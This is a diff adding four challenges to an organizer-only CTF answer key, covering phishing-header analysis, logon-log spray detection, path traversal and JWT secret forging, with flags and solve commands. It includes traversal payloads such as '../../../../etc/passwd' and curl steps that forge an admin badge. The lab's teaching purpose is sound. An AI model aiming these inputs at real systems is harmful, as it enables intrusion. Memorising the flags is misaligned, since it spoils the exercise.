@@ -1,6 +1,6 @@
 # Answer Key (organizer reference - not for participants)
 
-Full solve steps + flags for all 23 challenges. Replace `<ip>` with the LAN
+Full solve steps + flags for all 28 challenges. Replace `<ip>` with the LAN
 IP printed by `./event.sh up`. Tiered hints (for participants) live in
 `ctfd-import/challenges.yml`, not here.
 
@@ -198,6 +198,67 @@ unzip -P gherkin417 locked_briefcase.zip && cat briefcase_contents.txt
 ```
 The zip uses classic ZipCrypto, so `unzip`, 7-Zip and Windows Explorer all
 open it.
+
+---
+
+## Extras (board challenges 25-28)
+
+Appended at the end of `challenges.yml`, so they are board challenges 25-28.
+Story-free. The downloads are built by `python3 extras/generate_all.py`
+(standard library only, deterministic). File Clerk and Forged Badge are
+`/ch10` and `/ch11` in `webapp/app.py`.
+
+### 25. Phish Tank (`payroll_update.eml`) - `flag{tinkercorp-salary-check.example}`
+Red flags in the headers: `From:` is `payroll@tlnkercorp.example` (an `l`
+for the `i`), `Reply-To:` is a free-mail address, `Return-Path:` and the
+first `Received:` are a bulk mailer at 198.51.100.23, and
+`Authentication-Results:` has `spf=fail`, `dkim=none`, `dmarc=fail`. The
+passwords go wherever the attached form posts:
+```
+sed -n '/^Content-Disposition: attachment/,/^--/p' payroll_update.eml | grep -E '^[A-Za-z0-9+/=]+$' | base64 -d | grep action
+#   <form method="POST" action="https://tinkercorp-salary-check.example/collect.php">
+```
+Decoys: the logo and privacy links in the attachment point at the real
+`www.tinkercorp.example`. The harvest host is only inside the Base64, so
+`grep` on the raw file does not find it.
+
+### 26. Night Watch (`winlogon_events.jsonl`) - `flag{helpdesk_adm1n}`
+```
+grep '"EventID": 4625' winlogon_events.jsonl | grep -o '"IpAddress": "[^"]*"' | sort | uniq -c | sort -rn
+#   42 198.51.100.66   <- external; next is a staff typo at 5
+grep 198.51.100.66 winlogon_events.jsonl | grep -v 4625     # 02:16:40 4624 LogonType 10 as svc_backup
+grep '"EventID": 4720' winlogon_events.jsonl
+```
+A password spray over Remote Desktop (02:09-02:16, 7 usernames x 6 rounds)
+hits `svc_backup`. At 02:18 `svc_backup` creates `helpdesk_adm1n` (4720) and
+adds it to Administrators (4732). Decoys: o.brandt creates `p.menon` at 11:06
+in office hours; s.paul mistypes on the VPN at 23:41; the real backup job
+logs in as `svc_backup` from 10.20.0.8 at 01:00 and 04:00 (network logon,
+not RDP).
+
+### 27. File Clerk (`/ch10`) - `flag{d0t_d0t_sl4sh_3sc4p3s_th3_f0ld3r}`
+`changelog.txt` says the notes moved to `/srv/clerk/private/admin_notes.txt`;
+the not-found error shows the full path (`/srv/clerk/public/...`).
+```
+http://<ip>:5000/ch10/download?file=../private/admin_notes.txt
+```
+`../../../../etc/passwd` also works (fake file, for show). The "disk" is a
+dict in `app.py`: the path is normalised and looked up there, so nothing
+real is ever read.
+
+### 28. Forged Badge (`/ch11`, `wordlist.txt`, `jwt_starter.py`) - `flag{w34k_s3cr3ts_f0rg3_b4dg3s}`
+The `badge` cookie is an HS256 JWT, payload
+`{"sub":"visitor-0412","name":"Guest Visitor","role":"visitor"}`. The secret
+is `gubbrinmorwex99`, a word in the Crack the Hash `wordlist.txt`.
+```
+cp /challenges/jwt_starter.py /challenges/wordlist.txt ~ && cd ~
+# fill the blank with `word`, set NEW_ROLE = "admin"
+python3 jwt_starter.py "$(curl -sI http://10.10.10.11:5000/ch11 | grep -o 'badge=[^;]*' | cut -d= -f2)"
+curl -s -b "badge=<New badge>" http://10.10.10.11:5000/ch11 | grep flag
+```
+In a browser: DevTools, Application/Storage, Cookies, paste the new badge
+over the `badge` value, reload. `"alg": "none"` badges and edited payloads
+with the old signature are rejected.
 
 ---
 
